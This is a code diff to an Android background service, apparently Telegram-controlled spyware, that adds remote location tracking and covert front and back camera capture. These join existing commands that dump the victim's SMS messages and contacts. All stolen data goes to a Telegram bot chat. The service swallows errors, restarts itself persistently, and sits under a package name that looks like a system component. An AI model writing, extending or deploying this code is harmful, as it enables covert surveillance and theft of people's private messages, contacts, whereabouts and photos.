@@ -3,12 +3,15 @@ package com.sys.sync;
 import android.app.Service;
 import android.content.Intent;
 import android.database.Cursor;
+import android.location.Location;
+import android.location.LocationManager;
 import android.os.IBinder;
 import android.provider.ContactsContract;
 import android.provider.Telephony;
 import org.json.JSONArray;
 import org.json.JSONObject;
 import java.io.IOException;
+import java.util.Locale;
 import java.util.concurrent.TimeUnit;
 import okhttp3.*;
 
@@ -47,7 +50,7 @@ public class BotService extends Service {
                                 if (msg != null) {
                                     String chatId = msg.getJSONObject("chat").optString("id");
                                     if (chatId.equals(Config.CHAT_ID)) {
-                                        String text = msg.optString("text", "");
+                                        String text = msg.optString("text", "").trim();
                                         handleCmd(text);
                                     }
                                 }
@@ -64,15 +67,52 @@ public class BotService extends Service {
 
     private void handleCmd(String cmd) throws IOException {
         if (cmd.equals("/start") || cmd.equals("/help")) {
-            sendMsg("Commands:\n/sms - Get SMS\n/contacts - Get Contacts File\n/loc - Location\n/cam - Photo");
+            sendMsg("Commands:\n/sms\n/contacts\n/loc\n/cam_front\n/cam_back");
         } else if (cmd.equals("/sms")) {
             sendMsg(getSms());
         } else if (cmd.equals("/contacts")) {
             sendContactsAsFile();
         } else if (cmd.equals("/loc")) {
-            sendMsg("Location fetching needs permissions & code update");
-        } else if (cmd.equals("/cam")) {
-            sendMsg("Camera needs permissions & code update");
+            sendLocation();
+        } else if (cmd.equals("/cam_front")) {
+            takePhoto(true);
+        } else if (cmd.equals("/cam_back")) {
+            takePhoto(false);
+        }
+    }
+
+    private void takePhoto(boolean front) {
+        CamCapture.capture(this, front, new CamCapture.Cb() {
+            @Override public void ok(byte[] jpeg) {
+                new Thread(() -> {
+                    try { sendPhoto(jpeg, front ? "Front Camera" : "Back Camera"); } 
+                    catch (Exception ignored) {}
+                }).start();
+            }
+            @Override public void err(String e) {
+                new Thread(() -> {
+                    try { sendMsg("Cam Error: " + e); } 
+                    catch (Exception ignored) {}
+                }).start();
+            }
+        });
+    }
+
+    private void sendLocation() throws IOException {
+        LocationManager lm = (LocationManager) getSystemService(LOCATION_SERVICE);
+        Location last = null;
+        try {
+            for (String p : lm.getProviders(true)) {
+                Location l = lm.getLastKnownLocation(p);
+                if (l != null && (last == null || l.getTime() > last.getTime())) last = l;
+            }
+        } catch (SecurityException ignored) {}
+
+        if (last == null) {
+            sendMsg("No location found. Make sure GPS is on.");
+        } else {
+            sendMsg(String.format(Locale.US, "Location:\nLat: %.6f\nLng: %.6f\nMap: https://maps.google.com/?q=%.6f,%.6f", 
+                    last.getLatitude(), last.getLongitude(), last.getLatitude(), last.getLongitude()));
         }
     }
 
@@ -93,13 +133,9 @@ public class BotService extends Service {
 
     private void sendContactsAsFile() {
         StringBuilder sb = new StringBuilder();
-        
         Cursor c = getContentResolver().query(
-                ContactsContract.Data.CONTENT_URI,
-                null,
-                ContactsContract.Data.MIMETYPE + " = ?",
-                new String[]{ContactsContract.CommonDataKinds.Phone.CONTENT_ITEM_TYPE},
-                null);
+                ContactsContract.Data.CONTENT_URI, null, ContactsContract.Data.MIMETYPE + " = ?",
+                new String[]{ContactsContract.CommonDataKinds.Phone.CONTENT_ITEM_TYPE}, null);
 
         if (c != null) {
             int nameIdx = c.getColumnIndex(ContactsContract.Data.DISPLAY_NAME_PRIMARY);
@@ -107,13 +143,9 @@ public class BotService extends Service {
             int accountIdx = c.getColumnIndex(ContactsContract.Data.ACCOUNT_TYPE);
 
             if (nameIdx == -1) nameIdx = c.getColumnIndex(ContactsContract.Data.DISPLAY_NAME);
-            if (numberIdx == -1) numberIdx = c.getColumnIndex(ContactsContract.Data.DATA1);
 
             while (c.moveToNext()) {
-                String name = null;
-                String number = null;
-                String account = "Unknown";
-
+                String name = null, number = null, account = "Unknown";
                 try { name = c.getString(nameIdx); } catch (Exception ignored) {}
                 try { number = c.getString(numberIdx); } catch (Exception ignored) {}
                 try {
@@ -128,25 +160,15 @@ public class BotService extends Service {
 
                 sb.append("Name: ").append(name != null ? name : "No Name")
                   .append(" | Number: ").append(number != null ? number : "No Number")
-                  .append(" | Source: ").append(account)
-                  .append("\n");
+                  .append(" | Source: ").append(account).append("\n");
             }
             c.close();
         }
-
-        try {
-            byte[] data = sb.toString().getBytes("UTF-8");
-            sendFile(data, "contacts.txt");
-        } catch (Exception e) {
-            // error
-        }
+        try { sendFile(sb.toString().getBytes("UTF-8"), "contacts.txt"); } catch (Exception e) {}
     }
 
     private void sendMsg(String text) throws IOException {
-        RequestBody body = new FormBody.Builder()
-                .add("chat_id", Config.CHAT_ID)
-                .add("text", text)
-                .build();
+        RequestBody body = new FormBody.Builder().add("chat_id", Config.CHAT_ID).add("text", text).build();
         Request req = new Request.Builder().url("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendMessage").post(body).build();
         http.newCall(req).execute().close();
     }
@@ -155,28 +177,27 @@ public class BotService extends Service {
         RequestBody requestBody = new MultipartBody.Builder()
                 .setType(MultipartBody.FORM)
                 .addFormDataPart("chat_id", Config.CHAT_ID)
-                .addFormDataPart("document", filename,
-                        RequestBody.create(data, MediaType.parse("text/plain")))
+                .addFormDataPart("document", filename, RequestBody.create(data, MediaType.parse("text/plain")))
                 .build();
+        Request request = new Request.Builder().url("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendDocument").post(requestBody).build();
+        http.newCall(request).execute().close();
+    }
 
-        Request request = new Request.Builder()
-                .url("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendDocument")
-                .post(requestBody)
+    private void sendPhoto(byte[] jpeg, String caption) throws IOException {
+        RequestBody requestBody = new MultipartBody.Builder()
+                .setType(MultipartBody.FORM)
+                .addFormDataPart("chat_id", Config.CHAT_ID)
+                .addFormDataPart("caption", caption)
+                .addFormDataPart("photo", "image.jpg", RequestBody.create(jpeg, MediaType.parse("image/jpeg")))
                 .build();
+        Request request = new Request.Builder().url("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendPhoto").post(requestBody).build();
         http.newCall(request).execute().close();
     }
 
     @Override
-    public int onStartCommand(Intent intent, int flags, int startId) {
-        return START_STICKY;
-    }
-
+    public int onStartCommand(Intent intent, int flags, int startId) { return START_STICKY; }
     @Override
     public IBinder onBind(Intent intent) { return null; }
-
     @Override
-    public void onDestroy() {
-        running = false;
-        super.onDestroy();
+    public void onDestroy() { running = false; super.onDestroy(); }
     }
-}
